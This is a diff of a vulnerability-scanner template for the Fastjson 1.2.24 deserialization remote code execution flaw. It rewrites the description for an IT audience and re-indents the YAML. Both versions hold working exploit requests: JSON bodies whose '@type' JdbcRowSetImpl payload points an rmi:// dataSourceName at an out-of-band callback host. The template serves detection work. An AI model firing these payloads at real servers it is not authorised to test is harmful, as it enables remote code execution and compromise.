@@ -4,11 +4,11 @@ info:
   name: Fastjson 1.2.24 - Remote Code Execution
   author: zh
   severity: critical
-  description: Fastjson 1.2.24 is susceptible to a deserialization remote code execution vulnerability.
+  description: The system uses Fastjson version 1.2.24, which has a critical security flaw. This allows an attacker to run unauthorized programs on the system, potentially leading to full control or data compromise. The IT team should update Fastjson to a secure version.
   reference:
-    - https://github.com/vulhub/vulhub/tree/master/fastjson/1.2.24-rce
-    - https://www.freebuf.com/vuls/208339.html
-    - https://github.com/wyzxxz/fastjson_rce_tool
+  - https://github.com/vulhub/vulhub/tree/master/fastjson/1.2.24-rce
+  - https://www.freebuf.com/vuls/208339.html
+  - https://github.com/wyzxxz/fastjson_rce_tool
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
     cvss-score: 10
@@ -18,42 +18,42 @@ info:
   tags: fastjson,rce,deserialization,oast,vulhub,vuln
 
 http:
-  - raw:
-      - |
-        POST / HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/json
+- raw:
+  - |
+    POST / HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/json
 
-        {
-            "b":{
-                "@type":"com.sun.rowset.JdbcRowSetImpl",
-                "dataSourceName":"rmi://{{interactsh-url}}/Exploit",
-                "autoCommit":true
-            }
+    {
+        "b":{
+            "@type":"com.sun.rowset.JdbcRowSetImpl",
+            "dataSourceName":"rmi://{{interactsh-url}}/Exploit",
+            "autoCommit":true
         }
-      - |
-        POST / HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/json
+    }
+  - |
+    POST / HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/json
 
-        {
-           "@type":"com.sun.rowset.JdbcRowSetImpl",
-           "dataSourceName":"rmi://{{interactsh-url}}/Exploit",
-           "autoCommit":true
-        }
+    {
+       "@type":"com.sun.rowset.JdbcRowSetImpl",
+       "dataSourceName":"rmi://{{interactsh-url}}/Exploit",
+       "autoCommit":true
+    }
 
-    stop-at-first-match: true
+  stop-at-first-match: true
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: interactsh_protocol # Confirms DNS Interaction
-        words:
-          - "dns"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol     # Confirms DNS Interaction
+    words:
+    - "dns"
 
-      - type: word
-        condition: and
-        words:
-          - "Internal Server Error"
-          - "500"
+  - type: word
+    condition: and
+    words:
+    - "Internal Server Error"
+    - "500"
 # digest: 4b0a00483046022100bdba623f2721a637e6bd72a90139456c68f36d579a7f197564be172c7f5ed16b022100f5fc9dcd6b310749b9a38d3e2e8d9cd8884a4840af4b57b57057a43eda4c913d:922c64590222798bb761d5b6d8e72950
